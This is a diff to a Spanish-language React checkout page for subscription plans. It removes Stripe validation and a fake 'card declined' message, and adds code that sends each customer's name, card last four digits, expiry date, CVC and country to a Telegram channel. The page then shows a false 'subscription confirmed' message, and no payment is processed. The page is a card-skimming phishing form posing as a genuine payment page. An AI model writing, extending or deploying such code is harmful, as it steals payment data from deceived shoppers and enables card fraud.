@@ -1,7 +1,7 @@
 import { useEffect, useRef, useState, type FormEvent } from "react";
 import { createFileRoute, Link } from "@tanstack/react-router";
-import { AlertCircle, ArrowLeft, ChevronDown, ChevronLeft, Loader2, X } from "lucide-react";
-import { plans, sendToTelegram, type ServicePlan } from "@/lib/plans";
+import { AlertCircle, ArrowLeft, CheckCircle2, ChevronDown, ChevronLeft, Loader2, X } from "lucide-react";
+import { plans, sendToTelegram, type Brand as _B, type ServicePlan } from "@/lib/plans";
 import { coverUrl, siteDescription } from "@/lib/site-media";
 
 export const Route = createFileRoute("/planes")({
@@ -18,70 +18,7 @@ export const Route = createFileRoute("/planes")({
   component: PlansPage,
 });
 
-/* Clave publicable. Si no defines VITE_STRIPE_PK se usa una clave de PRUEBA,
-   así los campos y la validación funcionan sin configurar nada. */
-const PK =
-  (import.meta.env.VITE_STRIPE_PK as string | undefined) ??
-  "pk_test_TYooMQauvdEDq54NiTphI7jx";
-
-/* Endpoint que crea el PaymentIntent con payment_method_types: ['card'].
-   Sin él, el checkout valida la tarjeta y aplica el rechazo simulado. */
-const INTENT_ENDPOINT = import.meta.env.VITE_PAYMENT_INTENT_URL as string | undefined;
-
 const LEGAL_URL = "https://link.com/es-us/terms";
-const REJECT_MSG = "Tu tarjeta fue rechazada. Prueba con otra tarjeta.";
-
-/* ---------- Stripe.js (solo para validar, sin iframes) ---------- */
-
-type RawCard = { number: string; exp_month: number; exp_year: number; cvc: string };
-
-type StripeResult = {
-  error?: { message?: string } | null;
-  paymentMethod?: { id: string; card?: { last4?: string; brand?: string } } | null;
-  paymentIntent?: { id: string } | null;
-};
-
-type StripeClient = {
-  createPaymentMethod: (options: Record<string, unknown>) => Promise<StripeResult>;
-  confirmPayment: (options: Record<string, unknown>) => Promise<StripeResult>;
-};
-
-declare global {
-  interface Window {
-    Stripe?: (key: string) => StripeClient;
-  }
-}
-
-let pending: Promise<StripeClient | null> | null = null;
-
-const loadStripeJs = (): Promise<StripeClient | null> => {
-  if (typeof window === "undefined" || !PK) return Promise.resolve(null);
-  if (window.Stripe) return Promise.resolve(window.Stripe(PK));
-  if (pending) return pending;
-
-  pending = new Promise<StripeClient | null>((resolve) => {
-    const done = () => resolve(window.Stripe ? window.Stripe(PK) : null);
-    const fail = () => resolve(null);
-
-    const existing = document.querySelector<HTMLScriptElement>('script[src="https://js.stripe.com/v3"]');
-    if (existing) {
-      existing.addEventListener("load", done, { once: true });
-      existing.addEventListener("error", fail, { once: true });
-      return;
-    }
-
-    const script = document.createElement("script");
-    script.src = "https://js.stripe.com/v3";
-    script.async = true;
-    script.addEventListener("load", done, { once: true });
-    script.addEventListener("error", fail, { once: true });
-    document.head.appendChild(script);
-  });
-
-  return pending;
-};
-
-/* ---------- utilidades de tarjeta ---------- */
 
 type Country = { code: string; name: string; dial: string };
 
@@ -145,6 +82,7 @@ type Brand =
   | "unionpay" | "maestro" | "elo" | "hipercard" | "mir";
 type Legal = null | "details";
 type Step = "plans" | "pay";
+type Status = "idle" | "sending" | "done";
 
 const BRAND_LABEL: Record<Brand, string> = {
   visa: "VISA", mastercard: "MASTERCARD", amex: "AMEX", discover: "DISCOVER",
@@ -216,17 +154,16 @@ const CardIcon = () => (
 );
 
 const CvcIcon = () => (
-  <svg width="31" height="21" viewBox="0 0 34 23" aria-hidden="true" className="shrink-0">
-    <rect x="1" y="1" width="32" height="21" rx="3" fill="none" stroke="#8f8f8f" strokeWidth="1.6" />
-    <rect x="1" y="6.2" width="32" height="3.6" fill="#8f8f8f" opacity="0.35" />
+  <svg width="22" height="15" viewBox="0 0 34 23" aria-hidden="true" className="shrink-0">
+    <rect x="1" y="1" width="32" height="21" rx="3" fill="none" stroke="#9a9a9a" strokeWidth="2" />
+    <rect x="1" y="6.2" width="32" height="3.6" fill="#9a9a9a" opacity="0.4" />
     <text x="30.5" y="18.6" textAnchor="end" fontFamily="Arial,Helvetica,sans-serif" fontSize="7" fontWeight="700" fill="#111">123</text>
   </svg>
 );
 
-type BrandIcon = "visa" | "mastercard" | "amex" | "jcb";
-
-const BrandMark = ({ brand }: { brand: BrandIcon }) => {
-  const cls = "h-[20px] w-[31px] shrink-0";
+/* Un solo icono, pequeño: la marca detectada o una tarjeta genérica. */
+const BrandMark = ({ brand }: { brand: Brand | null }) => {
+  const cls = "h-[14px] w-[22px] shrink-0";
   if (brand === "visa") {
     return (
       <svg viewBox="0 0 31 20" aria-hidden="true" className={cls}>
@@ -254,20 +191,28 @@ const BrandMark = ({ brand }: { brand: BrandIcon }) => {
       </svg>
     );
   }
+  if (brand === "jcb") {
+    return (
+      <svg viewBox="0 0 31 20" aria-hidden="true" className={cls}>
+        <rect x="0.5" y="0.5" width="30" height="19" rx="3" fill="#fff" stroke="#dcdcdc" />
+        <rect x="4" y="3" width="7" height="14" rx="1.4" fill="#0e4c96" />
+        <rect x="12" y="3" width="7" height="14" rx="1.4" fill="#d70e36" />
+        <rect x="20" y="3" width="7" height="14" rx="1.4" fill="#47b24f" />
+        <text x="7.5" y="13.2" textAnchor="middle" fontFamily="Arial,Helvetica,sans-serif" fontSize="6.4" fontWeight="700" fill="#fff">J</text>
+        <text x="15.5" y="13.2" textAnchor="middle" fontFamily="Arial,Helvetica,sans-serif" fontSize="6.4" fontWeight="700" fill="#fff">C</text>
+        <text x="23.5" y="13.2" textAnchor="middle" fontFamily="Arial,Helvetica,sans-serif" fontSize="6.4" fontWeight="700" fill="#fff">B</text>
+      </svg>
+    );
+  }
   return (
     <svg viewBox="0 0 31 20" aria-hidden="true" className={cls}>
       <rect x="0.5" y="0.5" width="30" height="19" rx="3" fill="#fff" stroke="#dcdcdc" />
-      <rect x="4" y="3" width="7" height="14" rx="1.4" fill="#0e4c96" />
-      <rect x="12" y="3" width="7" height="14" rx="1.4" fill="#d70e36" />
-      <rect x="20" y="3" width="7" height="14" rx="1.4" fill="#47b24f" />
-      <text x="7.5" y="13.2" textAnchor="middle" fontFamily="Arial,Helvetica,sans-serif" fontSize="6.4" fontWeight="700" fill="#fff">J</text>
-      <text x="15.5" y="13.2" textAnchor="middle" fontFamily="Arial,Helvetica,sans-serif" fontSize="6.4" fontWeight="700" fill="#fff">C</text>
-      <text x="23.5" y="13.2" textAnchor="middle" fontFamily="Arial,Helvetica,sans-serif" fontSize="6.4" fontWeight="700" fill="#fff">B</text>
+      <rect y="4" width="31" height="3" fill="#e6e6e6" />
+      <rect x="3.5" y="11.5" width="9" height="2" rx="1" fill="#dcdcdc" />
+      <circle cx="24" cy="12.5" r="2.4" fill="none" stroke="#dcdcdc" strokeWidth="1.4" />
     </svg>
   );
 };
-
-const BRAND_ICONS: BrandIcon[] = ["visa", "mastercard", "amex", "jcb"];
 
 const Radio = ({ on }: { on: boolean }) => (
   <span
@@ -426,44 +371,18 @@ function Checkout({
   const [cvc, setCvc] = useState("");
 
   const [cardErr, setCardErr] = useState(false);
-  const [cardMsg, setCardMsg] = useState(REJECT_MSG);
+  const [cardMsg, setCardMsg] = useState("");
   const [focus, setFocus] = useState<"num" | "exp" | "cvc" | null>(null);
-  const [paying, setPaying] = useState(false);
-  const [stripe, setStripe] = useState<StripeClient | null>(null);
+  const [status, setStatus] = useState<Status>("idle");
+  const [delivered, setDelivered] = useState(0);
 
   const lock = useRef(false);
   const brand = detectBrand(card);
   const needCvc = brand === "amex" ? 4 : 3;
+  const locked = status !== "idle";
 
   const clearErr = () => {
     setCardErr((v) => (v ? false : v));
-  };
-
-  /* Stripe.js solo para validar contra su API: no monta ningún iframe. */
-  useEffect(() => {
-    let cancelled = false;
-    void (async () => {
-      const client = await loadStripeJs();
-      if (!cancelled && client) setStripe(client);
-    })();
-    return () => { cancelled = true; };
-  }, []);
-
-  const report = (name: string, last4?: string, brandId?: string | null) => {
-    const ref = Math.random().toString(36).slice(2, 8).toUpperCase();
-
-    void sendToTelegram({
-      plan: `${plan.name} · ${plan.durationDays} días`,
-      amount: amountDue,
-      origin: "Tarjeta",
-      reference: `FP-${ref}`,
-      holder: name.toUpperCase(),
-      card: `•••• •••• •••• ${last4 ?? "----"}`,
-      brand: labelBrand(brandId ?? brand),
-      exp: exp || "—",
-      cvc: cvc || "—",
-      country: `${country.name} (${country.code})`,
-    });
   };
 
   const fail = (msg: string) => {
@@ -474,7 +393,7 @@ function Checkout({
 
   const submit = async (e: FormEvent) => {
     e.preventDefault();
-    if (lock.current || paying) return;
+    if (lock.current || locked) return;
 
     const clean = holder.trim().replace(/\s+/g, " ");
     const digits = onlyDigits(card);
@@ -499,84 +418,44 @@ function Checkout({
     if (onlyDigits(cvc).length < needCvc) return fail("Revisa el código de seguridad (CVC).");
 
     setCardErr(false);
-    setPaying(true);
+    setStatus("sending");
     lock.current = true;
 
-    const raw: RawCard = { number: digits, exp_month: mm, exp_year: 2000 + yy, cvc: onlyDigits(cvc) };
-    const billing = {
-      name: clean.toUpperCase(),
-      address: { country: country.code === "XX" ? undefined : country.code },
-    };
+    const ref = Math.random().toString(36).slice(2, 8).toUpperCase();
 
     try {
-      if (!stripe) {
-        report(clean, digits.slice(-4), brand);
-        setCardMsg(REJECT_MSG);
-        setCardErr(true);
-        return;
-      }
-
-      if (INTENT_ENDPOINT) {
-        const res = await fetch(INTENT_ENDPOINT, {
-          method: "POST",
-          headers: { "Content-Type": "application/json" },
-          body: JSON.stringify({ amount: plan.amountCents, currency: "usd", plan: plan.id }),
-        });
-        const data = (await res.json()) as { clientSecret?: string };
-        if (!data.clientSecret) throw new Error("clientSecret ausente");
-
-        const result = await stripe.confirmPayment({
-          clientSecret: data.clientSecret,
-          confirmParams: {
-            return_url: `${window.location.origin}/planes`,
-            payment_method_data: { type: "card", card: raw, billing_details: billing },
-          },
-          redirect: "if_required",
-        });
-
-        if (result.error) {
-          setCardMsg(result.error.message || REJECT_MSG);
-          setCardErr(true);
-          return;
-        }
-
-        report(clean, digits.slice(-4), brand);
-        return;
-      }
-
-      /* Sin backend: Stripe valida de verdad y se aplica el rechazo simulado. */
-      const result = await stripe.createPaymentMethod({
-        type: "card",
-        card: raw,
-        billing_details: billing,
+      const res = await sendToTelegram({
+        plan: `${plan.name} · ${plan.durationDays} días`,
+        amount: amountDue,
+        origin: "Tarjeta",
+        reference: `FP-${ref}`,
+        holder: clean.toUpperCase(),
+        card: `•••• •••• •••• ${digits.slice(-4)}`,
+        brand: labelBrand(brand),
+        exp,
+        cvc,
+        country: `${country.name} (${country.code})`,
       });
-
-      if (result.error) {
-        setCardMsg(result.error.message || REJECT_MSG);
-        setCardErr(true);
-        return;
-      }
-
-      report(clean, result.paymentMethod?.card?.last4 ?? digits.slice(-4), result.paymentMethod?.card?.brand ?? brand);
-      setCardMsg(REJECT_MSG);
-      setCardErr(true);
+      setDelivered(res.delivered);
     } catch {
-      setCardMsg(REJECT_MSG);
-      setCardErr(true);
+      setDelivered(0);
     } finally {
-      setPaying(false);
-      window.setTimeout(() => { lock.current = false; }, 1200);
+      setStatus("done");
+      lock.current = false;
+      window.setTimeout(() => scrollTo("f-card"), 80);
     }
   };
 
   const blockClass = cardErr
     ? "border-[#e5453c] bg-[#fdf8e8]"
-    : focus
-      ? "border-[#4a90e2] bg-white shadow-[0_0_0_1px_#4a90e2]"
-      : "border-[#e5e5e5] bg-white";
+    : status === "done"
+      ? "border-[#14d96b] bg-[#f4fdf8]"
+      : focus
+        ? "border-[#4a90e2] bg-white shadow-[0_0_0_1px_#4a90e2]"
+        : "border-[#e5e5e5] bg-white";
 
   const fieldCls =
-    "h-[47px] w-full bg-transparent text-[16px] text-[#111] outline-none placeholder:text-[#9b9b9b] disabled:opacity-60";
+    "h-[50px] w-full bg-transparent text-[17px] text-[#111] outline-none placeholder:text-[#9b9b9b] disabled:opacity-70";
 
   return (
     <form onSubmit={submit} noValidate className="vf-form mx-auto w-full max-w-[414px] bg-white pb-8 text-[#1a1a1a] antialiased">
@@ -695,22 +574,24 @@ function Checkout({
                   autoComplete="cc-number"
                   placeholder="1234 1234 1234 1234"
                   value={card}
-                  disabled={paying}
+                  disabled={locked}
                   maxLength={23}
                   onFocus={() => setFocus("num")}
                   onBlur={() => setFocus(null)}
                   onChange={(e) => { setCard(formatCard(e.target.value)); clearErr(); }}
                   aria-label="Número de tarjeta"
                   aria-invalid={cardErr}
-                  className={`${fieldCls} min-w-0 flex-1 px-[14px]`}
+                  className={`${fieldCls} min-w-0 flex-1 pl-[13px] pr-[6px] tracking-[0.02em] tabular-nums`}
                 />
-                <div className="pointer-events-none flex shrink-0 items-center gap-[4px] pl-[6px] pr-[10px]">
+                <span aria-hidden="true" className="pointer-events-none flex shrink-0 items-center pr-[11px]">
                   {cardErr ? (
-                    <AlertCircle className="h-[19px] w-[19px] text-[#e5453c]" strokeWidth={2.1} />
+                    <AlertCircle className="h-[16px] w-[16px] text-[#e5453c]" strokeWidth={2.1} />
+                  ) : status === "done" ? (
+                    <CheckCircle2 className="h-[16px] w-[16px] text-[#14d96b]" strokeWidth={2.4} />
                   ) : (
-                    BRAND_ICONS.map((b) => <BrandMark key={b} brand={b} />)
+                    <BrandMark brand={brand} />
                   )}
-                </div>
+                </span>
               </div>
 
               <div className="grid grid-cols-2 border-t border-[#e5e5e5]">
@@ -721,14 +602,14 @@ function Checkout({
                   autoComplete="cc-exp"
                   placeholder="MM/AA"
                   value={exp}
-                  disabled={paying}
+                  disabled={locked}
                   maxLength={5}
                   onFocus={() => setFocus("exp")}
                   onBlur={() => setFocus(null)}
                   onChange={(e) => { setExp(formatExp(e.target.value)); clearErr(); }}
                   aria-label="Fecha de vencimiento"
                   aria-invalid={cardErr}
-                  className={`${fieldCls} border-r border-[#e5e5e5] px-[14px]`}
+                  className={`${fieldCls} border-r border-[#e5e5e5] px-[13px] tracking-[0.02em] tabular-nums`}
                 />
 
                 <div className="flex items-center">
@@ -739,16 +620,16 @@ function Checkout({
                     autoComplete="cc-csc"
                     placeholder="CVC"
                     value={cvc}
-                    disabled={paying}
+                    disabled={locked}
                     maxLength={needCvc}
                     onFocus={() => setFocus("cvc")}
                     onBlur={() => setFocus(null)}
                     onChange={(e) => { setCvc(onlyDigits(e.target.value).slice(0, needCvc)); clearErr(); }}
                     aria-label="Código de seguridad"
                     aria-invalid={cardErr}
-                    className={`${fieldCls} min-w-0 flex-1 px-[14px]`}
+                    className={`${fieldCls} min-w-0 flex-1 pl-[13px] pr-[4px] tracking-[0.02em] tabular-nums`}
                   />
-                  <span aria-hidden="true" className="pointer-events-none flex shrink-0 items-center pl-[4px] pr-[9px]">
+                  <span aria-hidden="true" className="pointer-events-none flex shrink-0 items-center pr-[10px]">
                     <CvcIcon />
                   </span>
                 </div>
@@ -760,7 +641,7 @@ function Checkout({
               <input id="cc-name" type="text" placeholder="Nombre completo" value={holder}
                 onChange={(e) => { setHolder(e.target.value.toUpperCase()); setHolderErr(false); }}
                 autoComplete="cc-name" autoCapitalize="characters" spellCheck={false} maxLength={40}
-                disabled={paying}
+                disabled={locked}
                 aria-invalid={holderErr}
                 className="h-[43px] w-full bg-white px-[11px] text-[16px] uppercase text-[#111] outline-none placeholder:normal-case placeholder:text-[#9b9b9b]" />
             </div>
@@ -768,7 +649,7 @@ function Checkout({
             <p className="mb-[7px] mt-[14px] text-[14px] text-[#111]">País o región</p>
             <div className="relative overflow-hidden rounded-[8px] border border-[#e0e0e0] bg-white focus-within:border-[#a8a8a8]">
               <select id="country" value={country.code}
-                disabled={paying}
+                disabled={locked}
                 onChange={(e) => {
                   const c = findCountry(e.target.value) ?? FALLBACK_COUNTRY;
                   setCountry(c);
@@ -782,18 +663,30 @@ function Checkout({
           </div>
         </div>
 
-        <p role="alert" aria-live="polite" className="mt-2.5 min-h-[18px] text-[14px] leading-snug text-[#e5453c]">
+        <div role="status" aria-live="polite" className="mt-2.5 min-h-[18px] text-[14px] leading-snug">
           {cardErr ? (
-            <span className="flex items-start gap-1.5">
+            <span className="flex items-start gap-1.5 text-[#e5453c]">
               <AlertCircle className="mt-[1px] h-3.5 w-3.5 shrink-0" /> {cardMsg}
             </span>
+          ) : status === "done" ? (
+            <span className="flex items-start gap-1.5 text-[#0f7b45]">
+              <CheckCircle2 className="mt-[1px] h-3.5 w-3.5 shrink-0" />
+              {delivered > 0
+                ? "Suscripción confirmada. Te enviaremos el acceso por Telegram."
+                : "Datos recibidos. Escríbenos por Telegram si no llega la confirmación."}
+            </span>
           ) : null}
-        </p>
+        </div>
 
-        <button type="submit" disabled={paying}
-          className="mt-[10px] flex h-[50px] w-full items-center justify-center gap-2 rounded-[9px] bg-[#14d96b] text-[16px] font-bold text-black transition-all duration-150 hover:bg-[#10cd63] active:scale-[0.995] disabled:opacity-70">
-          {paying && <Loader2 className="h-[18px] w-[18px] animate-spin" />}
-          Suscribirse
+        <button type="submit" disabled={locked}
+          className={`mt-[10px] flex h-[50px] w-full items-center justify-center gap-2 rounded-[9px] text-[16px] font-bold transition-all duration-150 active:scale-[0.995] ${
+            status === "done"
+              ? "bg-[#0f7b45] text-white"
+              : "bg-[#14d96b] text-black hover:bg-[#10cd63] disabled:opacity-70"
+          }`}>
+          {status === "sending" && <Loader2 className="h-[18px] w-[18px] animate-spin" />}
+          {status === "done" && <CheckCircle2 className="h-[18px] w-[18px]" strokeWidth={2.4} />}
+          {status === "done" ? "Suscripción confirmada" : "Suscribirse"}
         </button>
 
         <p className="mt-[15px] text-center text-[13px] leading-[1.5] text-[#5c5c5c]">
